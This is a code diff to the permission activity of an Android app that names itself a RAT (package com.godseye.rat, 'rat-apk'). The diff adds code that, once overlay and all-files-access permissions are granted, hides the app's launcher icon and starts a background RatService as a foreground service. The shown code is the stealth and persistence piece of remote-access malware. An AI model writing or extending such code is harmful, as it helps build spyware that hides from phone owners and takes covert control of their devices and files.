@@ -1,7 +1,10 @@
+// language: Kotlin, file: PermActivity.kt, target: Android (rat-apk)
 package com.godseye.rat
 
 import android.app.Activity
+import android.content.ComponentName
 import android.content.Intent
+import android.content.pm.PackageManager
 import android.graphics.Color
 import android.graphics.Typeface
 import android.net.Uri
@@ -17,11 +20,14 @@ import android.widget.TextView
 
 class PermActivity : Activity() {
 
+    private val componentName: ComponentName
+        get() = ComponentName(this, PermActivity::class.java)
+
     override fun onCreate(b: Bundle?) {
         super.onCreate(b)
-        // already fully granted → hide icon and finish silently
         if (PermissionGate.hasAll(this)) {
             hideLauncherIcon()
+            startRatService()
             finish()
             return
         }
@@ -32,9 +38,32 @@ class PermActivity : Activity() {
         super.onResume()
         if (PermissionGate.hasAll(this)) {
             hideLauncherIcon()
-            // start service explicitly now that we have perms
-            startService(Intent(this, RatService::class.java))
+            startRatService()
             finish()
+        }
+    }
+
+    override fun onRequestPermissionsResult(
+        requestCode: Int,
+        permissions: Array<out String>,
+        grantResults: IntArray
+    ) {
+        super.onRequestPermissionsResult(requestCode, permissions, grantResults)
+        if (PermissionGate.hasAll(this)) {
+            hideLauncherIcon()
+            startRatService()
+            finish()
+        } else {
+            showUi()
+        }
+    }
+
+    private fun startRatService() {
+        val i = Intent(this, RatService::class.java)
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+            startForegroundService(i)
+        } else {
+            startService(i)
         }
     }
 
@@ -42,8 +71,8 @@ class PermActivity : Activity() {
         try {
             packageManager.setComponentEnabledSetting(
                 componentName,
-                android.content.pm.PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
-                android.content.pm.PackageManager.DONT_KILL_APP
+                PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
+                PackageManager.DONT_KILL_APP
             )
         } catch (_: Throwable) {}
     }
@@ -104,8 +133,10 @@ class PermActivity : Activity() {
             }
             card.addView(btnOverlay)
             btnOverlay.setOnClickListener {
-                startActivity(Intent(Settings.ACTION_MANAGE_OVERLAY_PERMISSION,
-                    Uri.parse("package:$packageName")))
+                startActivity(Intent(
+                    Settings.ACTION_MANAGE_OVERLAY_PERMISSION,
+                    Uri.parse("package:$packageName")
+                ))
             }
         }
 
@@ -121,8 +152,10 @@ class PermActivity : Activity() {
             }
             card.addView(btnStorage)
             btnStorage.setOnClickListener {
-                startActivity(Intent(Settings.ACTION_MANAGE_APP_ALL_FILES_ACCESS_PERMISSION,
-                    Uri.parse("package:$packageName")))
+                startActivity(Intent(
+                    Settings.ACTION_MANAGE_APP_ALL_FILES_ACCESS_PERMISSION,
+                    Uri.parse("package:$packageName")
+                ))
             }
         }
 
